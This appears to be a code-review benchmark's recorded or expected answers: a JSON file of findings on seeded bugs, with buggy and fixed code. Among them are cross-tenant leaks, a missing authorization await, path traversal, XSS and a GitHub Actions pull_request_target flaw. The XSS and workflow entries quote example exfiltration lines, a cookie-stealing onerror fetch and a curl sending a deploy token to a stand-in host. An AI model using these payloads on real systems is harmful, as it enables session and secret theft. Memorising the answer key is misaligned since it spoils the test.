@@ -1,0 +1,323 @@
+{
+ "async-foreach-transaction": {
+  "estimated_effort_to_review_[1-5]": 2,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "src/orders/fulfil.ts\n",
+    "issue_header": "Async forEach not awaited\n",
+    "issue_content": "`Array.prototype.forEach` does not await async callbacks. The `forEach` call returns immediately, so the subsequent `UPDATE orders SET status = 'fulfilled'` query executes before the stock decrements and `stock_moves` inserts have completed. This means the order can be marked fulfilled while stock is not yet decremented, and the transaction may commit before all per-line queries finish. The original `for...of` loop correctly awaited each iteration sequentially.\n",
+    "start_line": 6,
+    "end_line": 9,
+    "existing_code": "order.lines.forEach(async (line) => {\n  await tx.query('UPDATE stock SET qty = qty - $1 WHERE sku = $2', [line.qty, line.sku])\n  await tx.query('INSERT INTO stock_moves (sku, qty, order_id) VALUES ($1, $2, $3)', [line.sku, -line.qty, order.id])\n})\n",
+    "improved_code": "for (const line of order.lines) {\n  await tx.query('UPDATE stock SET qty = qty - $1 WHERE sku = $2', [line.qty, line.sku])\n  await tx.query('INSERT INTO stock_moves (sku, qty, order_id) VALUES ($1, $2, $3)', [line.sku, -line.qty, order.id])\n}\n"
+   }
+  ],
+  "security_concerns": "No\n"
+ },
+ "cache-key-missing-tenant": {
+  "estimated_effort_to_review_[1-5]": 1,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "src/reports/summary.ts\n",
+    "issue_header": "Cross-tenant data leak\n",
+    "issue_content": "The cache key is `summary:${month}` but the DB query filters by both `tenant_id` and `month`. Tenant A's summary for a given month gets cached, and when Tenant B requests the same month they will receive Tenant A's invoice data from the cache. This is a data-leak bug across tenants. The key must include `tenantId`, e.g. `summary:${tenantId}:${month}`.\n",
+    "start_line": 5,
+    "end_line": 5,
+    "existing_code": "const key = `summary:${month}`\n",
+    "improved_code": "const key = `summary:${tenantId}:${month}`\n"
+   }
+  ],
+  "security_concerns": "Cross-tenant data exposure: The cache key omits `tenantId`, so a cached summary written by one tenant is served to any other tenant requesting the same month. This leaks financial data (invoice category totals) between tenants, which is a multi-tenant isolation violation.\n"
+ },
+ "clean-extract-function": {
+  "estimated_effort_to_review_[1-5]": 1,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [],
+  "security_concerns": "No"
+ },
+ "clean-logging": {
+  "estimated_effort_to_review_[1-5]": 1,
+  "relevant_tests": false,
+  "key_issues_to_review": [],
+  "security_concerns": false
+ },
+ "clean-parallel-reads": {
+  "estimated_effort_to_review_[1-5]": 1,
+  "relevant_tests": false,
+  "key_issues_to_review": [],
+  "security_concerns": false
+ },
+ "jwt-expiry-units": {
+  "estimated_effort_to_review_[1-5]": 2,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "src/auth/verify.ts\n",
+    "issue_header": "Unit Mismatch\n",
+    "issue_content": "The JWT `exp` claim is a NumericDate in **seconds** since epoch (per RFC 7519), but it is compared against `Date.now()` which returns **milliseconds**. The condition `cached.exp > Date.now()` will therefore always be `false` (e.g. `1700000000 > 1700000000000`), meaning the cache is never hit and every call falls through to `jwt.verify`. The caching layer is effectively dead code.\n",
+    "start_line": 13,
+    "end_line": 13,
+    "existing_code": "if (cached && cached.exp > Date.now()) {\n",
+    "improved_code": "if (cached && cached.exp * 1000 > Date.now()) {\n"
+   },
+   {
+    "relevant_file": "src/auth/verify.ts\n",
+    "issue_header": "Unbounded Cache\n",
+    "issue_content": "The `cache` Map grows without bound. Expired entries are never deleted—only skipped on a subsequent lookup for the same token. Over time, as distinct tokens are verified, memory usage increases indefinitely. A simple size cap or periodic sweep of expired entries would prevent this leak.\n",
+    "start_line": 9,
+    "end_line": 9,
+    "existing_code": "const cache = new Map<string, Claims>()\n",
+    "improved_code": "const cache = new Map<string, Claims>()\nconst MAX_CACHE_SIZE = 10000\nfunction evictExpired() {\n  const now = Date.now()\n  for (const [key, val] of cache) {\n    if (val.exp * 1000 <= now) cache.delete(key)\n  }\n  while (cache.size > MAX_CACHE_SIZE) {\n    const first = cache.keys().next().value\n    if (first === undefined) break\n    cache.delete(first)\n  }\n}\n"
+   }
+  ],
+  "security_concerns": "No\n"
+ },
+ "large-mixed": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": false,
+  "key_issues_to_review": [
+   {
+    "relevant_file": "src/jobs/cleanup.ts\n",
+    "issue_header": "SQL Precedence Bug\n",
+    "issue_content": "Due to SQL operator precedence, `AND` binds tighter than `OR`, so the query is interpreted as `(tenant_id = $1 AND expires_at < now()) OR (revoked_at IS NOT NULL)`. This means it deletes sessions with `revoked_at IS NOT NULL` across ALL tenants, not just the target tenant. This is a cross-tenant data deletion bug.\n",
+    "start_line": 5,
+    "end_line": 8,
+    "existing_code": "`DELETE FROM sessions\n  WHERE tenant_id = $1\n  AND expires_at < now()\n   OR revoked_at IS NOT NULL`,\n",
+    "improved_code": "`DELETE FROM sessions\n  WHERE tenant_id = $1\n    AND (expires_at < now() OR revoked_at IS NOT NULL)`,\n"
+   },
+   {
+    "relevant_file": "src/documents/download.ts\n",
+    "issue_header": "Permission Check Bypassed\n",
+    "issue_content": "`canAccess` is an async function returning `Promise<boolean>`, but it is called without `await`. The `if (!canAccess(req.user, doc))` check tests the truthiness of a Promise object, which is always truthy, so the 403 branch is never reached. Any user can download any document regardless of ownership or sharing.\n",
+    "start_line": 11,
+    "end_line": 11,
+    "existing_code": "if (!canAccess(req.user, doc)) {\n",
+    "improved_code": "if (!(await canAccess(req.user, doc))) {\n"
+   },
+   {
+    "relevant_file": "src/billing/charge.ts\n",
+    "issue_header": "Lock Leak on Error\n",
+    "issue_content": "The old code used `try/finally` to guarantee `release()` is called. The new code calls `release()` only after `gateway.charge()` succeeds. If `balances.get()` or `gateway.charge()` throws, the lock is never released, permanently blocking all subsequent charges for that account.\n",
+    "start_line": 5,
+    "end_line": 13,
+    "existing_code": "    export async function charge(accountId: string, cents: number) {\n  const release = await locks.acquire(accountId)\n  const balance = await balances.get(accountId)\n  if (balance.frozen) {\n    throw new Error('account frozen')\n  }\n  const receipt = await gateway.charge(accountId, cents)\n  release()\n  return receipt\n}\n",
+    "improved_code": "    export async function charge(accountId: string, cents: number) {\n  const release = await locks.acquire(accountId)\n  try {\n    const balance = await balances.get(accountId)\n    if (balance.frozen) {\n      throw new Error('account frozen')\n    }\n    return await gateway.charge(accountId, cents)\n  } finally {\n    release()\n  }\n}\n"
+   },
+   {
+    "relevant_file": "src/http/client.ts\n",
+    "issue_header": "Retries Not Disableable\n",
+    "issue_content": "The comment states \"0 disables retries\", but `options.retries || 3` treats `0` as falsy and falls back to `3`. A caller passing `retries: 0` to avoid retrying a non-idempotent POST will still get 3 retries. Should use `??` (nullish coalescing) instead.\n",
+    "start_line": 8,
+    "end_line": 8,
+    "existing_code": "const retries = options.retries || 3\n",
+    "improved_code": "const retries = options.retries ?? 3\n"
+   },
+   {
+    "relevant_file": "src/reports/summary.ts\n",
+    "issue_header": "Cross-Tenant Cache Leak\n",
+    "issue_content": "The Redis cache key is `summary:${month}` and does not include `tenantId`. Two different tenants requesting the same month will share the same key, so the second tenant receives the first tenant's invoice data. The key should incorporate the tenant identifier.\n",
+    "start_line": 5,
+    "end_line": 5,
+    "existing_code": "const key = `summary:${month}`\n",
+    "improved_code": "const key = `summary:${tenantId}:${month}`\n"
+   }
+  ],
+  "security_concerns": "Cross-tenant data exposure: The cache key in `src/reports/summary.ts` omits `tenantId`, so one tenant's invoice summary is served to another tenant hitting the same month. Additionally, the missing `await` on `canAccess` in `src/documents/download.ts` effectively removes the authorization check, allowing any authenticated user to download any document.\n"
+ },
+ "late-binding-closure": {
+  "estimated_effort_to_review_[1-5]": 1,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "app/scheduler.py\n",
+    "issue_header": "Late-binding closure bug\n",
+    "issue_content": "The lambda `lambda: sync_tenant(tenant)` captures the loop variable `tenant` by reference. Since `queue.every_hour` schedules the callback to run later, by the time any of the scheduled tasks execute, `tenant` will hold the value from the last iteration of the `for` loop. This means every scheduled task will sync the last tenant instead of its own. The fix is to bind the current value via a default argument: `lambda t=tenant: sync_tenant(t)`.\n",
+    "start_line": 6,
+    "end_line": 6,
+    "existing_code": "queue.every_hour(lambda: sync_tenant(tenant))\n",
+    "improved_code": "queue.every_hour(lambda t=tenant: sync_tenant(t))\n"
+   }
+  ],
+  "security_concerns": "No\n"
+ },
+ "lock-not-released": {
+  "estimated_effort_to_review_[1-5]": 2,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "src/billing/charge.ts\n",
+    "issue_header": "Lock Leak\n",
+    "issue_content": "The lock acquired via `locks.acquire(accountId)` is never released if an exception is thrown. In the old code, `release()` was in a `finally` block guaranteeing cleanup. In the new code, `release()` is only called on the happy path after `gateway.charge()` succeeds. If `balances.get()` throws, the frozen-account check throws, or `gateway.charge()` throws, the lock is leaked permanently, causing subsequent calls for that account to deadlock or starve.\n",
+    "start_line": 6,
+    "end_line": 13,
+    "existing_code": "const release = await locks.acquire(accountId)\nconst balance = await balances.get(accountId)\nif (balance.frozen) {\n  throw new Error('account frozen')\n}\nconst receipt = await gateway.charge(accountId, cents)\nrelease()\nreturn receipt\n",
+    "improved_code": "const release = await locks.acquire(accountId)\ntry {\n  const balance = await balances.get(accountId)\n  if (balance.frozen) {\n    throw new Error('account frozen')\n  }\n  const receipt = await gateway.charge(accountId, cents)\n  return receipt\n} finally {\n  release()\n}\n"
+   }
+  ],
+  "security_concerns": "No\n"
+ },
+ "missing-await-authz": {
+  "estimated_effort_to_review_[1-5]": 2,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "src/documents/download.ts\n",
+    "issue_header": "Security: Access check bypassed\n",
+    "issue_content": "`canAccess` is an async function returning `Promise<boolean>`, but it is called without `await` on line 11. A Promise object is always truthy, so `!canAccess(req.user, doc)` is always `false`, meaning the 403 branch is never reached. This effectively removes all access control on the download endpoint, allowing any authenticated user to download any document.\n",
+    "start_line": 11,
+    "end_line": 11,
+    "existing_code": "if (!canAccess(req.user, doc)) {\n",
+    "improved_code": "if (!(await canAccess(req.user, doc))) {\n"
+   }
+  ],
+  "security_concerns": "Broken access control: The permission check on the document download endpoint is non-functional because `canAccess` (an async function) is called without `await`. The resulting Promise is always truthy, so the 403 response is never sent. Any authenticated user can download any document regardless of ownership or share permissions.\n"
+ },
+ "pagination-off-by-one": {
+  "estimated_effort_to_review_[1-5]": 1,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "src/users/list.ts\n",
+    "issue_header": "Off-by-one pagination\n",
+    "issue_content": "The comment states pages are numbered from 1, but `offset = page * limit` skips `limit` rows on page 1. For example, with `page=1, limit=10`, the offset is 10 instead of 0, so the first 10 users are never returned. The correct formula is `(page - 1) * limit`.\n",
+    "start_line": 5,
+    "end_line": 5,
+    "existing_code": "const offset = page * limit\n",
+    "improved_code": "const offset = (page - 1) * limit\n"
+   }
+  ],
+  "security_concerns": "No"
+ },
+ "path-traversal": {
+  "estimated_effort_to_review_[1-5]": 2,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "src/files/read.ts\n",
+    "issue_header": "Path Traversal\n",
+    "issue_content": "The `startsWith('/srv')` check is too permissive and allows path traversal outside the intended `/srv/uploads` directory. An attacker can pass `name=../config` (or `name=../secrets/keys.json`), which resolves to `/srv/config` (or `/srv/secrets/keys.json`) via `path.join`. Since that path starts with `/srv`, the check passes and the file is served. The old code restricted access to a strict allowlist of two filenames; the new code broadens access to the entire `/srv` tree. Additionally, `startsWith('/srv')` would also match unrelated paths like `/srvuploads/...`. The check should verify the resolved path is within `ROOT` specifically.\n",
+    "start_line": 9,
+    "end_line": 12,
+    "existing_code": "const target = path.join(ROOT, name)\nif (!target.startsWith('/srv')) {\n  return res.status(404).end()\n}\n",
+    "improved_code": "const target = path.resolve(ROOT, name)\nif (!target.startsWith(ROOT + path.sep)) {\n  return res.status(404).end()\n}\n"
+   }
+  ],
+  "security_concerns": "Path traversal: The `startsWith('/srv')` guard does not confine file access to the intended `/srv/uploads` directory. A request like `?name=../config` resolves to `/srv/config`, passes the check, and is served to the caller. This exposes any file readable by the server process under the broader `/srv` tree (e.g. `/srv/secrets/`, `/srv/other-app/data.db`). The old code used a strict allowlist of two filenames; the new code removes that protection and replaces it with a check that is one directory level too broad.\n"
+ },
+ "rm-empty-variable": {
+  "estimated_effort_to_review_[1-5]": 1,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "scripts/clean.sh\n",
+    "issue_header": "Catastrophic rm\n",
+    "issue_content": "The variable `$BUILD_DIR` is unquoted in `rm -rf $BUILD_DIR/*` and there is no argument validation (the old `${1:?...}` guard was removed). If the script is invoked without an argument, `BUILD_DIR` is empty and the command becomes `rm -rf /*`, which would attempt to delete the entire filesystem. Even with a valid argument, an unquoted variable containing spaces would cause word splitting and target unintended paths.\n",
+    "start_line": 3,
+    "end_line": 4,
+    "existing_code": "BUILD_DIR=\"$1\"\nrm -rf $BUILD_DIR/*\n",
+    "improved_code": "BUILD_DIR=\"${1:?usage: clean.sh <build-dir>}\"\nrm -rf -- \"${BUILD_DIR:?}/\"*\n"
+   },
+   {
+    "relevant_file": "scripts/clean.sh\n",
+    "issue_header": "Removed error handling\n",
+    "issue_content": "`set -euo pipefail` was removed. Without `set -e`, the script continues after a failed `rm` (e.g., permission denied) and still prints \"cleaned\", masking the failure. Without `set -u`, a missing `$1` silently becomes an empty string rather than erroring, which compounds the unquoted-variable risk above.\n",
+    "start_line": 2,
+    "end_line": 2,
+    "existing_code": "",
+    "improved_code": "set -euo pipefail\n"
+   }
+  ],
+  "security_concerns": "No\n"
+ },
+ "sql-precedence-cross-tenant": {
+  "estimated_effort_to_review_[1-5]": 1,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "src/jobs/cleanup.ts\n",
+    "issue_header": "SQL Precedence Bug\n",
+    "issue_content": "Due to SQL operator precedence, `AND` binds tighter than `OR`, so the query is interpreted as `(tenant_id = $1 AND expires_at < now()) OR (revoked_at IS NOT NULL)`. The `OR revoked_at IS NOT NULL` clause is not scoped to the tenant, meaning this will delete sessions belonging to **all** tenants where `revoked_at` is set, not just the target tenant. This is a cross-tenant data deletion bug. Parentheses are needed around the `OR` condition to scope it to the tenant filter.\n",
+    "start_line": 7,
+    "end_line": 8,
+    "existing_code": "AND expires_at < now()\n OR revoked_at IS NOT NULL\n",
+    "improved_code": "AND (expires_at < now() OR revoked_at IS NOT NULL)\n"
+   }
+  ],
+  "security_concerns": "Cross-tenant data deletion: The `OR revoked_at IS NOT NULL` clause escapes the `tenant_id` filter due to SQL operator precedence (`AND` > `OR`). In a multi-tenant environment, calling `purgeExpired('tenant-A')` will also delete revoked sessions belonging to every other tenant. This is a data integrity and isolation violation.\n"
+ },
+ "swallowed-error-reports-success": {
+  "estimated_effort_to_review_[1-5]": 1,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "app/backup.py\n",
+    "issue_header": "Silent failure\n",
+    "issue_content": "Removing `check=True` means a non-zero exit from `pg_dump` (e.g. database unreachable, permission denied) no longer raises an exception. Combined with the blanket `except Exception` and the unconditional `return True`, the function now always reports success even when the backup file is empty or corrupt. Callers have no way to detect or react to a failed backup.\n",
+    "start_line": 8,
+    "end_line": 13,
+    "existing_code": "try:\n    with open(target, \"wb\") as out:\n        subprocess.run([\"pg_dump\", \"-Fc\", database], stdout=out)\nexcept Exception:\n    log.debug(\"backup failed\")\nreturn True\n",
+    "improved_code": "try:\n    with open(target, \"wb\") as out:\n        subprocess.run([\"pg_dump\", \"-Fc\", database], stdout=out, check=True)\nexcept Exception:\n    log.warning(\"backup failed for database %s\", database, exc_info=True)\n    return False\nreturn True\n"
+   },
+   {
+    "relevant_file": "app/backup.py\n",
+    "issue_header": "Log level too low\n",
+    "issue_content": "A backup failure is logged at `DEBUG` level, which is typically suppressed in production. This makes the failure effectively invisible in normal operations. At minimum `WARNING` (or `ERROR`) should be used so operators can notice a failed backup.\n",
+    "start_line": 12,
+    "end_line": 12,
+    "existing_code": "    log.debug(\"backup failed\")\n",
+    "improved_code": "    log.warning(\"backup failed for database %s\", database, exc_info=True)\n"
+   }
+  ],
+  "security_concerns": "No\n"
+ },
+ "vue-v-html-xss": {
+  "estimated_effort_to_review_[1-5]": 1,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "src/components/Comment.vue\n",
+    "issue_header": "XSS Vulnerability\n",
+    "issue_content": "The comment body is user-supplied content rendered via `v-html`, which injects raw HTML without sanitization. An attacker can embed malicious markup (e.g. `<img src=x onerror=\"alert(document.cookie)\">` or `<script>…</script>`) in the `body` prop, and it will execute in the viewer's browser. The previous `{{ body }}` interpolation was safe because Vue auto-escapes it. The fix is to avoid `v-html` entirely and use CSS `white-space: pre-line` to render line breaks, or to sanitize the HTML with a library like DOMPurify before rendering.\n",
+    "start_line": 5,
+    "end_line": 11,
+    "existing_code": "const formatted = computed(() => props.body.replace(/\\n/g, '<br>'))\n</script>\n\n<template>\n  <article>\n    <h4>{{ author }}</h4>\n    <p v-html=\"formatted\" />\n  </article>\n</template>\n",
+    "improved_code": "</script>\n\n<template>\n  <article>\n    <h4>{{ author }}</h4>\n    <p class=\"whitespace-pre-line\">{{ body }}</p>\n  </article>\n</template>\n"
+   }
+  ],
+  "security_concerns": "XSS (Cross-Site Scripting): The `body` prop is user-provided comment text that is rendered with `v-html` after only replacing `\\n` with `<br>`. Because `v-html` bypasses Vue's automatic HTML escaping, any HTML or script tags embedded in the comment body will be executed in the browser. For example, a comment body of `<img src=x onerror=\"fetch('https://evil.example/steal?c='+document.cookie)\">` would exfiltrate the session cookie. This is a direct, exploitable injection vulnerability.\n"
+ },
+ "workflow-pwn-request": {
+  "estimated_effort_to_review_[1-5]": 2,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": ".github/workflows/preview.yml\n",
+    "issue_header": "Security Vulnerability\n",
+    "issue_content": "Using `pull_request_target` with `contents: write` while checking out the PR's head SHA (`github.event.pull_request.head.sha`) is a well-known critical vulnerability. `pull_request_target` runs in the base repository's context with access to all secrets, but the checked-out code is attacker-controlled (from a fork). An attacker can submit a PR whose workflow file replaces the build step with a command that exfiltrates `DEPLOY_TOKEN` (e.g., `curl https://evil.com?token=$DEPLOY_TOKEN`) or uses the `contents: write` permission to push malicious code to the repository. The safe alternatives are: (1) use `pull_request` (sandboxed fork context, no secrets), or (2) keep `pull_request_target` but check out the base branch (not the PR head) and only use the PR SHA for read-only operations.\n",
+    "start_line": 3,
+    "end_line": 15,
+    "existing_code": "pull_request_target:\npermissions:\ncontents: write\njobs:\n  build:\n    runs-on: [self-hosted, linux]\n    steps:\n      - uses: actions/checkout@v5\n      with:\n        ref: ${{ github.event.pull_request.head.sha }}\n      - run: npm ci && npm run build\n      env:\n        DEPLOY_TOKEN: ${{ secrets.DEPLOY_TOKEN }}\n",
+    "improved_code": "pull_request:\npermissions:\ncontents: read\njobs:\n  build:\n    runs-on: [self-hosted, linux]\n    steps:\n      - uses: actions/checkout@v5\n      - run: npm ci && npm run build\n"
+   }
+  ],
+  "security_concerns": "Critical secret exfiltration via `pull_request_target`: The workflow uses `pull_request_target` (which grants access to repository secrets) combined with checking out the untrusted PR head commit and `contents: write` permission. An attacker submitting a malicious PR can modify the workflow to exfiltrate `DEPLOY_TOKEN` (e.g., by replacing the build step with a `curl` to an external endpoint) or push arbitrary code to the repository. This is a well-documented GitHub Actions vulnerability pattern.\n"
+ },
+ "zero-replaced-by-default": {
+  "estimated_effort_to_review_[1-5]": 1,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "src/http/client.ts\n",
+    "issue_header": "Retry count bug\n",
+    "issue_content": "Changing `??` to `||` makes `retries: 0` fall through to the default of 3, because `0` is falsy. The doc comment explicitly states \"0 disables retries, required for non-idempotent calls,\" so a caller passing `retries: 0` to avoid retrying a non-idempotent request (e.g. POST) will silently get 3 retries instead, risking duplicate side-effects.\n",
+    "start_line": 8,
+    "end_line": 8,
+    "existing_code": "const retries = options.retries || 3\n",
+    "improved_code": "const retries = options.retries ?? 3\n"
+   }
+  ],
+  "security_concerns": "No\n"
+ }
+}
